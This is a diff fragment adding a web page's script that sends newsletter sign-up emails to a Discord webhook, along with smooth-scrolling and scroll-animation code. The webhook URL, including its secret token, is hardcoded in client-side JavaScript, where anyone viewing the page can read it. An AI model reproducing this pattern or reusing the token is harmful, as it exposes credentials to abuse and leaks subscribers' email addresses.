+            // Create Discord embed for newsletter subscription
+            const discordData = {
+                embeds: [{
+                    title: "New Newsletter Subscription",
+                    color: 5814783,
+                    fields: [
+                        {
+                            name: "Email",
+                            value: email,
+                            inline: false
+                        }
+                    ],
+                    footer: {
+                        text: `Subscription Date: ${new Date().toLocaleString()}`
+                    }
+                }]
+            };
+            
+            // Replace YOUR_NEWSLETTER_WEBHOOK_URL with your actual Discord webhook URL
+            const webhookUrl = 'https://discord.com/api/webhooks/1497001383650656350/Z4IdJxkkMdUt5c3XdjvcERwaQrVUgsmrSJEjgDPiFLUeMaXLD9hd2LFAgeLL5LthBrex';
+            
+            // Send the request
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(discordData)
+            })
+            .then(response => {
+                if (response.ok) {
+                    // Reset form
+                    document.getElementById('newsletterForm').reset();
+                    
+                    // Show success notification
+                    showNotification('You have been subscribed to our newsletter!', 'success');
+                } else {
+                    throw new Error('Network response was not ok');
+                }
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                
+                // Show error notification
+                showNotification('Failed to subscribe. Please try again.', 'error');
+            });
+        });
+
+        // Smooth scrolling for anchor links
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                
+                const targetId = this.getAttribute('href').substring(1);
+                const targetElement = document.getElementById(targetId);
+                
+                if (targetElement) {
+                    window.scrollTo({
+                        top: targetElement.offsetTop - 70,
+                        behavior: 'smooth'
+                    });
+                }
+            });
+        });
+
+        // Add animation on scroll
+        window.addEventListener('scroll', function() {
+            const elements = document.querySelectorAll('.feature-item, .testimonial-card, .product-card');
+            
+            elements.forEach(element => {
+                const elementTop = element.getBoundingClientRect().top;
+                const elementBottom = element.getBoundingClientRect().bottom;
+                
+                if (elementTop < window.innerHeight && elementBottom > 0) {
+                    element.classList.add('animate');
+                }
+            });
+        });
+    </script>
+</body>
+</html>
